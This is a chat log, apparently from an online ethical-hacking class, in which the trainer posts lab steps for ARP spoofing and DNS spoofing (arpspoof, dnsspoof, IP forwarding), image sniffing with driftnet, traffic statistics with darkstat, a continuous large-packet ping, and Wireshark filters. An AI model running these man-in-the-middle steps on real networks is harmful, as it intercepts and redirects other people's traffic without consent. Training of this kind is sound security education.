@@ -1,0 +1,45 @@
+00:20:02	HS Trainer:	dns (port 53) traffic sniffing with man in the middle attack:===============================================Step 1: 1st create a file in desktop of Kali Linux with file name host.txt . After that write kali linux ip address  *.*Step 2: open terminal 1 and type: sudo suStep 3: echo 1 > /proc/sys/net/ipv4/ip_forwardStep 4: arpspoof -t routerip targetipStep 5: open terminal 2 and type:sudo suStep 6: arpspoof -t targetip routeripStep 7: open terminal 3 and typesudo suStep 8: dnsspoof -f [location of host.txt file] -i eth0 host [TARGETIP] and udp port 53then ask the target to open any website of their choice in their browserStep 9: if in kali linux , if you observe results , then task is  completed.
+00:26:51	HS Trainer:	dns (port 53) traffic sniffing with man in the middle attack:===============================================Step 1: 1st create a file in desktop of Kali Linux with file name host.txt . After that write kali linux ip address  *.*Step 2: open terminal 1 and type: sudo suStep 3: echo 1 > /proc/sys/net/ipv4/ip_forwardStep 4: arpspoof -t routerip targetipStep 5: open terminal 2 and type:sudo suStep 6: arpspoof -t targetip routeripStep 7: open terminal 3 and typesudo suStep 8: dnsspoof -f [location of host.txt file] -i eth0 host [TARGETIP] and udp port 53then ask the target to open any website of their choice in their browserStep 9: if in kali linux , if you observe results , then task is  completed.
+00:38:22	subhani shaik:	How do we know the target IP in real scenarios?
+00:42:41	subhani shaik:	Thank you sir
+00:51:47	HS Trainer:	sudo apt install driftnet
+00:52:51	subhani shaik:	1
+01:03:16	HS Trainer:	Practical :Image sniffing for http websites using driftnetsudo apt install driftnetsudo apt update -ysudo apt install driftnetsudo suecho 1 > /proc/sys/net/ipv4/ip_forwarddriftnet -v -i eth0
+01:03:25	HS Trainer:	Practical :Image sniffing for http websites using driftnetsudo apt install driftnetsudo apt update -ysudo apt install driftnetsudo suecho 1 > /proc/sys/net/ipv4/ip_forwarddriftnet -v -i eth0
+01:06:26	Javed P:	(driftnet:3635): Gtk-WARNING **: 19:20:02.077: cannot open display: Fri Aug 02 19:20:02 2024 - info: child process 3635 exited with status 1
+01:06:35	Javed P:	getting this erro
+01:07:00	HS Trainer:	Replying to "getting this erro"
+
+did you ran the command sudo su
+01:07:02	HS Trainer:	Replying to "getting this erro"
+
+1st
+01:07:50	Javed P:	Replying to "getting this erro"
+
+yes sir
+01:09:52	Javed P:	Replying to "getting this erro"
+
+ok sir
+01:13:01	Javed P:	Replying to "getting this erro"
+
+ok sir
+01:13:20	subhani shaik:	Is it scan entire network?
+01:14:10	subhani shaik:	Ok sir
+01:17:51	HS Trainer:	sudo apt install darkstat
+01:29:48	HS Trainer:	Practical:Sniffing network traffic and analyzing the network traffic in statistical scenario using darkstat1. sudo apt install darkstat2. sudo darkstat -b 0.0.0.0 -i eth03. open browser and open the page http://127.0.0.1:667
+01:31:04	subhani shaik:	What is the command that we need to use it from our windows machine?
+01:32:06	HS Trainer:	From windows command prompt you can type:ping -l (packetsize) targetip -t
+01:35:11	subhani shaik:	Thank you sir.
+01:35:19	HS Trainer:	Replying to "Thank you sir."
+
+welcome
+01:35:24	Javed P:	can we configure time period , by default it is 60 seconds
+01:35:41	HS Trainer:	Replying to "can we configure tim..."
+
+I never test like that
+01:37:05	subhani shaik:	If we need to monitor traffic more than one adapter?
+01:39:53	subhani shaik:	Thank you sir
+01:40:53	HS Trainer:	break for 10 minutes
+02:25:15	HS Trainer:	To view raw traffic of any tcp port1. tcp.port==To view raw traffic of any UDP portudp.port==
+02:27:22	HS Trainer:	Display filter to monitor a particular ip addressip.addr==
+03:06:05	HS Trainer:	filetype:pdf wireshark display filter cheat sheet
